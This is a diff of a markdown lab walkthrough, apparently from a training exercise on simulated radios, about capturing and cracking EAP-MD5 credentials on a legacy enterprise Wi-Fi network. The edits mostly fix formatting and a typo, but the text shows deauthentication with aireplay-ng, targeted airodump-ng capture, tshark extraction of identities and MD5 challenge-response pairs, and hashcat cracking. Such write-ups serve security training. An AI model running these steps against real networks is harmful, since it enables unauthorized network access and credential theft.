@@ -84,6 +84,7 @@ user@ip-10-66-157-163:~$
 ```
 
 Cleaned up any potential processes that can interfere with monitor mode on our radio interface of wlan0: 
+
 ```bash 
 user@ip-10-66-157-163:~$ sudo airmon-ng check kill 
 
@@ -126,6 +127,7 @@ phy65	wlan63		mac80211_hwsim	Software simulator of 802.11 radio(s) for mac80211
 user@ip-10-66-157-163:~$ 
 ```
 Since the above command complained about two more potential processes that may interfere with monitor mode, I ran "check kill" one more time. I also re-checked if our wlan0 interface is successfully in monitor mode. Confirmed it being "on" via  iwconfig's "wlan0mon  IEEE 802.11  Mode:Monitor  Frequency:2.412 GHz  Tx-Power=20 dBm" and iw's "Interface wlan0mon...type monitor":  
+
 ```bash 
 user@ip-10-66-157-163:~$ iwconfig
 #... 
@@ -190,9 +192,9 @@ In this example, CorpNet-Legacy is the network that this organisation kept for t
 - It operates on channel 44 at BSSID F0:9F:CB:3F:BC:27, and a single station is attached to it at 64:32:A8:AD:AB:53.
 
 ```bash 
-user@ip-10-67-157-143:~$ sudo airodump-ng -c 44 --bssid F0:9F:CB:3F:BC:27 -w md5 wlan0mon
-05:40:44  Created capture file "md5-01.cap".
+sudo airodump-ng -c 44 --bssid F0:9F:CB:3F:BC:27 -w md5 wlan0mon
 
+05:40:44  Created capture file "md5-01.cap".
 
  CH 44 ][ Elapsed: 2 mins ][ 2026-12-30 05:43 
 
@@ -227,7 +229,7 @@ user@ip-10-67-157-143:~$ sudo aireplay-ng -0 4 -a F0:9F:CB:3F:BC:27 -c 64:32:A8:
 
 Stopped the airodump-ng capture (Ctrl+C) above, then ran the md5-02.cap file airodump-ng captures thru tshark:  
 ```bash 
-user@ip-10-67-157-143:~$ sudo tshark -r md5-02.cap -Y eap -T fields -e wlan.sa -e eap.code -e eap.type -e eap.identity
+sudo tshark -r md5-02.cap -Y eap -T fields -e wlan.sa -e eap.code -e eap.type -e eap.identity
 #...
 #wlan.sa            eap.code  eap.type  eap.identity
 f0:9f:cb:3f:bc:27	1	      1	        
@@ -254,9 +256,9 @@ In the above output,
 - That gives us one part of the credential, and we would still need the password that goes with it.
 
 ```bash 
-user@ip-10-67-157-143:~$ sudo tshark -r md5-02.cap -Y 'eap.type==4' -T fields -e eap.code -e eap.id -e eap.md5.value
+sudo tshark -r md5-02.cap -Y 'eap.type==4' -T fields -e eap.code -e eap.id -e eap.md5.value
 #...
-#eap.code   eap.id  eap.md5.value
+#eap.code   eap.id   eap.md5.value
 1	        69	    de6df2e603d618e006a981ecadb0fc3c
 2	        69	    9f92e260cde262cba19632be1ce04191
 1	        201	    87b2bd62c5ec84065d9e20af3f05b913
@@ -266,8 +268,9 @@ user@ip-10-67-157-143:~$ sudo tshark -r md5-02.cap -Y 'eap.type==4' -T fields -e
 #...
 ```
 
-These rows are read in pairs by identifier. 
-For identifier 89 the network transmitted 
+These rows are read in pairs by identifier (eap.id). 
+
+For identifier 69 the network transmitted 
 - the challenge de6d...fc3c, 
 - and the station answered with 9f92...4191. 
 
@@ -325,7 +328,7 @@ EOF
 ```
 
 Used CyberChef's "To Base" recipe to convert tshark's decimal identifier values - 69 - to hexadecimal for hashcat - 45 for the first exchange. Same deal for decimal 64 to 40 in hexadecimal, 158 to 9e.   
-<br /><img src="images/" width="1000" /><br />
+<br /><img src="images/deci-to-hex.png" width="1000" /><br />
 
 
 Ran the hashcat cracking command against the wifi-passwords.txt word list:  
@@ -413,9 +416,12 @@ supported      =>  EAP-TTLS_CHAP
 supported      =>  EAP-FAST_MSCHAPv2
 supported      =>  EAP-FAST_GTC
 supported      =>  EAP-FAST_OTP
+
 ```
 
 
+
+## Task 6: 
 
 
 
